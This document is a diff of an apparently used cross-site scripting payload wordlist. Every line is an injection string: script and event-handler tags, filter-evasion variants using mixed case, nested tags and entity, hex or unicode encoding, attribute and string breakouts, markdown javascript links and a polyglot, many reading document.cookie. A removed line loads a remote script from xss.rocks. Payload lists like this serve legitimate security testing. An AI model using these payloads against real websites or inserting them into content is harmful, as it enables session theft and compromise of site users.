@@ -1,43 +1,60 @@
-import('data:text/javascript,alert(1)')
-import('data:text/javascript,confirm(1)')
-import('data:text/javascript,prompt(1)')
-@import'javascript:alert(1)';
-@import'javascript:confirm(1)';
-@import'javascript:prompt(1)';
-<script>import('data:text/javascript,alert(1)')</script>
 <script>alert(1)</script>
+<script>alert(document.domain)</script>
+<script>alert(document.cookie)</script>
 <script>confirm(1)</script>
 <script>prompt(1)</script>
-<script>alert(document.domain)</script>
-<script>confirm(document.domain)</script>
-<script>prompt(document.domain)</script>
-<script>alert(document.cookie)</script>
-<script>confirm(document.cookie)</script>
-<script>prompt(document.cookie)</script>
-<script>alert(window.origin)</script>
-<script src=//xss.rocks/xss.js></script>
-"><img src=x onerror=alert(1)>
-"><img src=x onerror=confirm(1)>
-"><img src=x onerror=prompt(1)>
-"><svg onload=alert(1)>
-"><svg onload=confirm(1)>
-"><svg onload=prompt(1)>
-<img src=x onerror=alert(1)//
-<img src=x onerror=confirm(1)>
-<img/src=x/onerror=prompt(1)>
+<img src=x onerror=alert(1)>
+<img src=x onerror=alert(document.domain)>
+<img src=x onerror=alert(document.cookie)>
+<svg onload=alert(1)>
+<svg onload=alert(document.domain)>
+<body onpageshow=alert(1)>
+<svg><animate onbegin=alert(1) attributeName=x dur=1s>
+<details open ontoggle=alert(1)>
+<video><source onerror=alert(1)>
+<script>alert`1`</script>
+<script>alert`document.domain`</script>
+<script>alert`document.cookie`</script>
+<img src=x onerror=alert`1`>
+<img src=x onerror=confirm`document.cookie`>
+<svg onload=prompt`1`>
+<svg onload=alert`document.domain`>
+<script>window.onerror=alert;throw 1</script>
+<script>window.onerror=confirm;throw document.domain</script>
+<ScRiPt>alert(1)</sCrIpT>
+<IMG SRC=x OnErRoR=alert(1)>
+<svg OnLoAd=alert(1)>
+<scr<script>ipt>alert(1)</scr</script>ipt>
 <svg/onload=alert(1)>
-<svg/onload=confirm(1)>
-<svg/onload=alert`1`>
-<svg/onload=confirm`1`>
-<svg/onload=prompt`1`>
-<a href=javascript:alert(1)>x</a>
-<a href=javascript:confirm(1)>x</a>
-<a href=javascript:prompt(1)>x</a>
-<a href="  javascript:alert(1)">x</a>
-<a href=" 	javascript:confirm(1)">x</a>
-<a href="JaVaScRiPt:prompt(1)">x</a>
+<img/src=x/onerror=alert(1)>
+<img%0asrc=x%0aonerror=alert(1)>
+<a%0aonmouseover/="alert(1)">
+<input type=hidden id=x onbeforematch=alert(1) hidden=until-found>
+<xss oncontentvisibilityautostatechange=alert(1) style=display:block;content-visibility:auto>
+<img src=x onerror="&#97;&#108;&#101;&#114;&#116;&#40;&#49;&#41;">
 <a href="java&#115;cript:alert(1)">x</a>
-<a href="java&#x09;script:confirm(1)">x</a>
-<a href="\x6a\x61\x76\x61\x73\x63\x72\x69\x70\x74:prompt(1)">x</a>
-<form><button formaction=javascript:alert(1)>x</button></form>
-<form><button formaction=javascript:confirm(1)>x</button></form>
+<a href="javascript:%61%6c%65%72%74%281%29">x</a>
+<a href="%256a%2561%2576%2561%2573%2563%2572%2569%2570%2574%253aalert(1)">x</a>
+<script>\u0061\u006c\u0065\u0072\u0074(1)</script>
+<script>\x61\x6c\x65\x72\x74(1)</script>
+"><svg onload=alert(1)>
+'><svg onload=alert(1)>
+" autofocus onfocus=alert(1) x="
+" onmouseover=alert(1) x="
+x onmouseover=alert(1)
+`><img src=x onerror=alert(1)>
+';alert(document.domain)//
+";alert(document.domain)//
+'-alert(1)-'
+</script><svg onload=alert(1)>
+<a href="javascript:alert(1)">x</a>
+<a href="javascript:alert`1`">x</a>
+<a href="JaVaScRiPt:alert(1)">x</a>
+<a href="  javascript:alert(1)">x</a>
+<a href="java&#9;script:alert(1)">x</a>
+<form><button formaction="javascript:alert(1)">x</button></form>
+<iframe src="javascript:alert(1)"></iframe>
+[x](javascript:alert(1))
+![x](onerror=alert(1))
+jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=alert() )//%0D%0A%0D%0A//</stYle/</titLe/</teXtarEa/</scRipt/--!>\x3csVg/<sVg/oNloAd=alert()//>\x3e
+'"><img src=x onerror=.1|alert`1`>
